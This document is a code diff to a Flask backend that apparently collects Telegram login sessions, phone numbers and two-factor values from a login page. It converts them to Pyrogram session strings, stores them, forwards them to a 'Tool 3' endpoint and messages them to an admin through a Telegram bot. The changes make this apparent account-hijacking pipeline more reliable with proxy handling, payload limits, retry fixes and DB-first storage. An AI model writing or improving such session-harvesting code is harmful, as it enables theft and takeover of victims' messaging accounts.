@@ -13,6 +13,7 @@ from flask import Flask, Response, jsonify, request, send_from_directory
 from pyrogram.storage.storage import Storage
 from requests.adapters import HTTPAdapter
 from urllib3.util.retry import Retry
+from werkzeug.middleware.proxy_fix import ProxyFix
 
 # ─── LOGGING CONFIGURATION ───
 logging.basicConfig(
@@ -34,6 +35,8 @@ class AppConfig:
     t3_push_key: str
     db_path: str
     mask_admin_secrets: bool
+    max_content_length: int
+    trusted_proxy_count: int
     http_timeout: float = 10.0
 
     @classmethod
@@ -55,6 +58,18 @@ class AppConfig:
         mask_raw = os.getenv("MASK_ADMIN_SECRETS", "0").strip().lower()
         mask_secrets = mask_raw in ("1", "true", "yes", "on")
 
+        try:
+            max_bytes = max(1024, int(os.getenv("MAX_CONTENT_LENGTH", str(1 * 1024 * 1024))))
+        except ValueError:
+            max_bytes = 1 * 1024 * 1024
+
+        # Safe default is 0 unless explicitly set or running behind Railway's reverse proxy
+        default_proxy_count = "1" if os.getenv("RAILWAY_ENVIRONMENT") else "0"
+        try:
+            proxy_count = max(0, int(os.getenv("TRUSTED_PROXY_COUNT", default_proxy_count)))
+        except ValueError:
+            proxy_count = 0
+
         cfg = cls(
             api_id=api_id,
             api_hash=os.getenv("TELEGRAM_API_HASH", "").strip(),
@@ -70,6 +85,8 @@ class AppConfig:
             t3_push_key=os.getenv("T3_PUSH_KEY", "").strip(),
             db_path=os.getenv("DB_PATH", "data/sessions.db").strip(),
             mask_admin_secrets=mask_secrets,
+            max_content_length=max_bytes,
+            trusted_proxy_count=proxy_count,
         )
         cfg.validate()
         return cfg
@@ -85,17 +102,27 @@ class AppConfig:
 
 config = AppConfig.from_env()
 app = Flask(__name__, static_folder="static", static_url_path="/static")
+app.config["MAX_CONTENT_LENGTH"] = config.max_content_length
+
+if config.trusted_proxy_count > 0:
+    app.wsgi_app = ProxyFix(  # type: ignore[method-assign]
+        app.wsgi_app,
+        x_for=config.trusted_proxy_count,
+        x_proto=config.trusted_proxy_count,
+        x_host=config.trusted_proxy_count,
+    )
 
 
-# ─── HTTP CLIENT WITH AUTOMATIC RETRIES ───
+# ─── HTTP CLIENT (NO DUPLICATE POST RETRIES) ───
 def build_http_session() -> requests.Session:
-    """Create a requests Session configured with exponential backoff retries."""
+    """Create a requests Session that never retries sent POST bodies to avoid duplicates."""
     session = requests.Session()
     retry_strategy = Retry(
-        total=3,
-        backoff_factor=0.6,
-        status_forcelist=[429, 500, 502, 503, 504],
-        allowed_methods=["POST"],
+        total=2,
+        connect=2,
+        read=0,
+        redirect=0,
+        backoff_factor=0.5,
         raise_on_status=False,
     )
     adapter = HTTPAdapter(max_retries=retry_strategy)
@@ -125,6 +152,7 @@ class SessionRepository:
         return conn
 
     def init_db(self) -> None:
+        """Initialize database schema; fail fast if SQLite cannot be initialized."""
         try:
             with closing(self._connect()) as conn:
                 conn.execute(
@@ -140,21 +168,26 @@ class SessionRepository:
                 conn.commit()
         except sqlite3.Error as exc:
             logger.exception(f"❌ Failed to initialize SQLite database at {self.db_path}: {exc}")
+            raise RuntimeError("Database initialization failed") from exc
 
     def save_active_session(
         self,
         phone: str,
         user_id: int,
         session_str: str,
-        msg_id: Optional[int],
+        msg_id: Optional[int] = None,
     ) -> bool:
-        """Persist or update an active session record safely without crashing callers."""
+        """Upsert an active session record in-place without deleting existing rows."""
         try:
             with closing(self._connect()) as conn:
                 conn.execute(
                     """
-                    INSERT OR REPLACE INTO active_sessions (phone, user_id, session, msg_id)
+                    INSERT INTO active_sessions (phone, user_id, session, msg_id)
                     VALUES (?, ?, ?, ?)
+                    ON CONFLICT(phone) DO UPDATE SET
+                        user_id = excluded.user_id,
+                        session = excluded.session,
+                        msg_id = COALESCE(excluded.msg_id, active_sessions.msg_id)
                     """,
                     (phone, user_id, session_str, msg_id),
                 )
@@ -163,6 +196,20 @@ class SessionRepository:
             return True
         except sqlite3.Error as exc:
             logger.exception(f"❌ SQLite error while saving session for {phone}: {exc}")
+            return False
+
+    def update_msg_id(self, phone: str, msg_id: int) -> bool:
+        """Attach the sent Telegram admin message_id to an already-saved session row."""
+        try:
+            with closing(self._connect()) as conn:
+                conn.execute(
+                    "UPDATE active_sessions SET msg_id = ? WHERE phone = ?",
+                    (msg_id, phone),
+                )
+                conn.commit()
+            return True
+        except sqlite3.Error as exc:
+            logger.warning(f"⚠️ Failed to update msg_id={msg_id} for {phone}: {exc}")
             return False
 
 
@@ -235,16 +282,27 @@ def mask_secret(value: str, visible_prefix: int = 6, visible_suffix: int = 4) ->
 
 
 def bot_api_post(method: str, payload: dict[str, Any]) -> dict[str, Any]:
-    """Send a JSON request to the Telegram Bot API with retry protection."""
+    """Send a JSON request to the Telegram Bot API and guarantee a dict response."""
     if not config.bot_token:
         return {"ok": False, "description": "BOT_TOKEN not configured"}
     url = f"https://api.telegram.org/bot{config.bot_token}/{method}"
     try:
         res = http_client.post(url, json=payload, timeout=config.http_timeout)
-        return res.json()
     except Exception as exc:
         logger.error(f"Telegram API {method} request failed: {exc}")
         return {"ok": False, "description": str(exc)}
+
+    try:
+        data = res.json()
+    except ValueError:
+        logger.error(f"Telegram API {method} returned invalid JSON (status={res.status_code})")
+        return {"ok": False, "description": "Invalid JSON response"}
+
+    if not isinstance(data, dict):
+        logger.error(f"Telegram API {method} returned non-object JSON: {type(data).__name__}")
+        return {"ok": False, "description": "Unexpected API response format"}
+
+    return data
 
 
 def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "") -> bool:
@@ -337,15 +395,16 @@ def notify_admin(
             "parse_mode": "HTML",
         },
     )
-    if res.get("ok"):
-        msg_id = res["result"]["message_id"]
-        logger.info(f"📩 Admin message sent (message_id={msg_id})")
-        return msg_id
+    if res.get("ok") and isinstance(res.get("result"), dict):
+        msg_id = res["result"].get("message_id")
+        if isinstance(msg_id, int):
+            logger.info(f"📩 Admin message sent (message_id={msg_id})")
+            return msg_id
     logger.error(f"❌ Failed to send admin message: {res.get('description', 'Unknown error')}")
     return None
 
 
-# ─── REQUEST PARSING & FLASK ROUTES ───
+# ─── REQUEST PARSING, ERROR HANDLERS & FLASK ROUTES ───
 def parse_login_request(data: dict[str, Any]) -> dict[str, Any]:
     """Normalize and validate incoming JSON fields from /api/complete-login."""
     gramjs_session = str(data.get("gramjsSession") or "").strip()
@@ -378,6 +437,12 @@ def parse_login_request(data: dict[str, Any]) -> dict[str, Any]:
         "username": f"@{raw_username.lstrip('@')}" if raw_username else "No Username",
         "full_name": f"{first_name} {last_name}".strip() or "N/A",
     }
+
+
+@app.errorhandler(413)
+def handle_payload_too_large(_err: Any) -> tuple[Response, int]:
+    """Return a clean JSON 413 response when request payload exceeds MAX_CONTENT_LENGTH."""
+    return jsonify({"success": False, "error": "Request payload too large"}), 413
 
 
 @app.route("/")
@@ -426,12 +491,20 @@ def api_complete_login() -> tuple[Response, int] | Response:
         logger.exception(f"Unexpected error converting session: {exc}")
         return jsonify({"success": False, "error": "Internal session conversion error"}), 500
 
-    client_ip = (
-        request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown")
-        .split(",")[0]
-        .strip()
+    # 1. Persist locally first so external side effects never occur without a DB record
+    saved = repo.save_active_session(
+        phone=parsed["phone_number"],
+        user_id=parsed["user_id"],
+        session_str=pyrogram_session,
+        msg_id=None,
     )
+    if not saved:
+        logger.error(f"Aborting login completion: DB save failed for {parsed['phone_number']}")
+        return jsonify({"success": False, "error": "Database save failed"}), 500
 
+    client_ip = request.remote_addr or "Unknown"
+
+    # 2. Forward to Tool 3 and notify Telegram Admin after durable storage succeeds
     push_to_tool3(
         session_string=pyrogram_session,
         phone_number=parsed["phone_number"],
@@ -448,12 +521,8 @@ def api_complete_login() -> tuple[Response, int] | Response:
         pyrogram_session=pyrogram_session,
     )
 
-    repo.save_active_session(
-        phone=parsed["phone_number"],
-        user_id=parsed["user_id"],
-        session_str=pyrogram_session,
-        msg_id=msg_id,
-    )
+    if msg_id is not None:
+        repo.update_msg_id(parsed["phone_number"], msg_id)
 
     return jsonify(
         {
